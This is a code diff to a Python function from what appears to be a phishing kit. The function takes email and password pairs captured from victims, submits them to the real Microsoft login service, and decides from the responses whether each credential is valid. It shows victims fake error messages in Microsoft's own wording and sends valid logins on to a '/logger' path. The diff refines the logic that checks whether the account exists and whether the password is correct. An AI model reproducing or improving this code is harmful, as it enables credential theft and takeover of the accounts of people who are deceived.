@@ -77,7 +77,7 @@ def verify_with_microsoft(email, password):
     })
 
     try:
-        # Step 1: Hit the real Microsoft login page to get tokens/context
+        # Step 1: Hit the real Microsoft login page
         login_url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize"
         params = {
             "client_id": "d3590ed6-2287-4a71-a398-b737ea3b7fce",
@@ -87,61 +87,80 @@ def verify_with_microsoft(email, password):
             "nonce": "phish_" + str(hash(email)),
         }
         r1 = session.get(login_url, params=params, timeout=15, allow_redirects=True)
+        html1 = r1.text
 
-        # Step 2: Find the form action URL and all hidden fields
-        html = r1.text
-
-        # Look for the sso_reload form or the main login form post URL
-        post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html)
+        # Find form action URL
+        post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html1)
         if not post_match:
-            post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html)
-        if not post_match:
-            # Fallback: use current URL
-            post_url = r1.url
-        else:
-            post_url = post_match.group(1)
-            if post_url.startswith("/"):
-                post_url = "https://login.microsoftonline.com" + post_url
+            post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html1)
+        post_url = post_match.group(1) if post_match else r1.url
+        if post_url.startswith("/"):
+            post_url = "https://login.microsoftonline.com" + post_url
 
-        # Extract all hidden input fields (ctx, utfl, etc.)
+        # Extract hidden fields
         form_data = {}
-        for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html):
+        for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html1):
             form_data[m.group(1)] = m.group(2)
-        # Also try reverse attribute order
-        for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html):
+        for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html1):
             form_data[m.group(1)] = m.group(2)
 
-        # Step 3: Submit email first
+        # Submit email
         form_data["login"] = email
         form_data["loginfmt"] = email
         form_data["type"] = "14"
 
         r2 = session.post(post_url, data=form_data, timeout=15, allow_redirects=True)
-
-        # Check if we got redirected to password page or an error
         html2 = r2.text
 
-        # If account doesn't exist, we'll see an error here
-        if "AADSTS50034" in html2 or "The account doesn't exist" in html2.lower():
+        # CHECK: Account doesn't exist
+        account_not_exist = [
+            "AADSTS50034",
+            "The account doesn't exist",
+            "Sign in with a different account",
+            "That Microsoft account doesn't exist",
+        ]
+        for indicator in account_not_exist:
+            if indicator.lower() in html2.lower():
+                return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
+
+        # CHECK: Check if we even got to a password page
+        password_page_indicators = [
+            'name="Password"',
+            'id="i0118"',  # Password input ID
+            'type="password"',
+        ]
+        found_password_page = any(ind in html2 for ind in password_page_indicators)
+
+        if not found_password_page:
+            # No password field found - likely invalid email or other error
+            # Check for any error message
+            error_in_email_step = [
+                "AADSTS",
+                "error",
+                "doesn't exist",
+                "not found",
+            ]
+            for err in error_in_email_step:
+                if err.lower() in html2.lower():
+                    return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
+
+            # If no clear error but no password page either, assume invalid
             return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
 
-        # Step 4: Now submit the password from the password page
+        # We have a password page - now submit the password
         pwd_form_data = {}
         for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html2):
             pwd_form_data[m.group(1)] = m.group(2)
         for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html2):
             pwd_form_data[m.group(1)] = m.group(2)
 
-        # Find the password form action
+        # Find password form action
         pwd_post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html2)
         if not pwd_post_match:
             pwd_post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html2)
-        if pwd_post_match:
-            pwd_post_url = pwd_post_match.group(1)
-            if pwd_post_url.startswith("/"):
-                pwd_post_url = "https://login.microsoftonline.com" + pwd_post_url
-        else:
-            pwd_post_url = r2.url
+        pwd_post_url = pwd_post_match.group(1) if pwd_post_match else r2.url
+        if pwd_post_url.startswith("/"):
+            pwd_post_url = "https://login.microsoftonline.com" + pwd_post_url
 
         pwd_form_data["login"] = email
         pwd_form_data["loginfmt"] = email
@@ -151,21 +170,21 @@ def verify_with_microsoft(email, password):
         r3 = session.post(pwd_post_url, data=pwd_form_data, timeout=15, allow_redirects=True)
         html3 = r3.text
 
-        # Step 5: Check result
-        # Wrong password indicators
-        wrong_indicators = [
+        # CHECK: Wrong password indicators
+        wrong_password_indicators = [
             "AADSTS50126",
             "The user name or password is incorrect",
             "Your account or password is incorrect",
-            "id=\"passwordError\"",
+            'id="passwordError"',
             "error code: 50126",
             "Sign in error",
+            "Your sign-in ID or password is incorrect",
         ]
-        for indicator in wrong_indicators:
+        for indicator in wrong_password_indicators:
             if indicator.lower() in html3.lower():
                 return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
 
-        # Check for MFA/consent page (means password was correct!)
+        # CHECK: Success indicators (MFA, consent, stay signed in, etc.)
         success_indicators = [
             "Approve a sign-in request",
             "authenticator",
@@ -173,23 +192,30 @@ def verify_with_microsoft(email, password):
             "Stay signed in",
             "More information required",
             "securityinfo",
+            "Don't show this again",
+            "Next: Microsoft Outlook",
         ]
         for indicator in success_indicators:
             if indicator.lower() in html3.lower():
-                return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/", "note": "password_correct_but_mfa_required"}
+                return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/", "note": "password_correct"}
 
-        # If no error found and we're on outlook/microsoft domain, assume valid
+        # CHECK: Final URL check
         final_url = r3.url.lower()
-        if "outlook" in final_url or "office" in final_url or "microsoft" in final_url:
-            if "error" not in final_url:
-                return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/"}
+        if "outlook" in final_url or "office.com" in final_url:
+            return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/"}
 
-        # Check for any remaining error
-        if "error" in html3.lower() and len(html3) < 50000:
-            return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
+        # If still on login page with no error, might be ambiguous
+        if "login.microsoftonline.com" in final_url and "error" not in final_url:
+            # Check response size - error pages are usually small
+            if len(html3) > 50000:
+                # Large page without obvious errors - could be MFA or consent
+                return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "likely_valid_large_response"}
+            else:
+                # Small page - probably an error we didn't catch
+                return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
 
-        # Default: if we got this far without clear errors, mark as unknown but don't block
-        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "ambiguous_result"}
+        # Default fallback
+        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "ambiguous_default"}
 
     except requests.exceptions.Timeout:
         print("[!] Verification timed out")
